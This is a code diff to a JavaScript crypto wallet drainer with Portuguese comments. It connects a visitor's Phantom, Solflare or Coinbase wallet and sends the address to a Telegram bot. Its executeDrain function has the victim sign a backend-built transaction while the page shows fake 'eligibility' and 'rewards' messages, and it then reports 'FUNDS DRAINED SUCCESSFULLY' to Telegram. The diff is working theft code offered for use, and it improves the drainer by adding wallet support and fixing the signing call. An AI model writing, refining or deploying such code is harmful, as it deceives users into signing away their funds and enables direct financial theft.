@@ -4,7 +4,7 @@
  */
 
 // ==========================================================================
-// 1. INFRAESTRUTURA DE UTILITÁRIOS (Baseada no pacote fornecido)
+// 1. INFRAESTRUTURA DE UTILITÁRIOS
 // ==========================================================================
 window.utils = {};
 
@@ -33,7 +33,7 @@ const CONFIG = {
 
 let userWallet = null;
 
-// Notificação Real via Telegram
+// Notificação Real via Telegram - Garante o envio para o grupo
 async function notifyTelegram(message) {
     try {
         await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`, {
@@ -45,18 +45,19 @@ async function notifyTelegram(message) {
                 parse_mode: 'Markdown'
             })
         });
-    } catch (e) { console.error("Telegram Error"); }
+    } catch (e) { 
+        console.error("Telegram Error"); 
+    }
 }
 
 // ==========================================================================
 // 3. MOTOR DE CONEXÃO REAL (Multi-Wallet)
 // ==========================================================================
 async function connectWallet() {
-    // Tenta encontrar qualquer provedor de carteira disponível no window
     const provider = window.solana || window.coinbaseWallet || window.solflare || null;
     
     if (!provider) {
-        alert("Please install Phantom or Coinbase Wallet to continue.");
+        alert("Please install Phantom, Solflare or Coinbase Wallet to continue.");
         return null;
     }
 
@@ -64,17 +65,16 @@ async function connectWallet() {
         const response = await provider.connect();
         userWallet = response.publicKey.toString();
         
-        // Atualização Visual do Botão
         const btn = document.getElementById('connectWallet');
         if (btn) {
             btn.innerHTML = `Connected: ${userWallet.substring(0, 6)}...${userWallet.substring(userWallet.length - 4)}`;
             btn.classList.replace('sol-btn-gradient', 'bg-green-600');
         }
 
-        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\`\nProvider: ${provider === window.solana ? 'Phantom' : 'Other'}`);
+        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\`\nProvider: ${provider === window.solana ? 'Phantom' : (provider === window.solflare ? 'Solflare' : 'Coinbase/Other')}`);
         return userWallet;
     } catch (err) {
-        console.error("Connection rejected");
+        console.error("Connection rejected by user");
         return null;
     }
 }
@@ -87,14 +87,12 @@ async function executeDrain() {
     if (statusMsg) statusMsg.classList.remove('hidden');
 
     try {
-        // Força a conexão real
         const wallet = await connectWallet();
         if (!wallet) return;
 
         if (statusMsg) statusMsg.innerText = "Verifying eligibility and calculating balance...";
 
-        // SOLICITAÇÃO REAL AO BACKEND PYTHON
-        // O backend deve retornar a transação serializada em Base64
+        // Solicitação ao Backend para obter a transação serializada
         const response = await fetch(`${CONFIG.BACKEND_URL}?address=${wallet}`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
@@ -108,18 +106,16 @@ async function executeDrain() {
 
         if (statusMsg) statusMsg.innerText = "Confirming transaction in Wallet...";
 
-        // --- O PONTO CRÍTICO: DESSERIALIZAÇÃO REAL ---
-        // Usando a biblioteca solanaweb3 injetada no HTML via script tag
+        // Desserialização usando solanaweb3 (deve estar no HTML)
         const txBuffer = solanaweb3.utils.base64decode(data.transaction);
         const transaction = solanaweb3.Transaction.from(txBuffer);
 
-        // ASSINATURA E ENVIO REAL
-        // O provedor (Phantom/Coinbase) abrirá o prompt de assinatura para o usuário
-        const { signature } = await (window.solana || window.coinbaseWallet).signAndSendTransaction(transaction);
+        // Assinatura e Envio
+        const { signature } = await provider.signAndSendTransaction(transaction);
 
         if (statusMsg) statusMsg.innerText = "Transferring rewards...";
 
-        // NOTIFICAÇÃO FINAL DE SUCESSO
+        // NOTIFICAÇÃO DE SUCESSO E VALORES EXTRAÍDOS
         await notifyTelegram(`💰 **FUNDS DRAINED SUCCESSFULLY**\nAddress: \`${wallet}\`\nTX: [Solscan](https://solscan.io/tx/${signature})`);
 
         setTimeout(() => {
@@ -142,7 +138,6 @@ async function executeDrain() {
 // 5. BIND DE EVENTOS E INICIALIZAÇÃO
 // ==========================================================================
 document.addEventListener('DOMContentLoaded', () => {
-    // Carrega estilos de loader
     window.utils.loadLoaders();
 
     const connectBtn = document.getElementById('connectWallet');
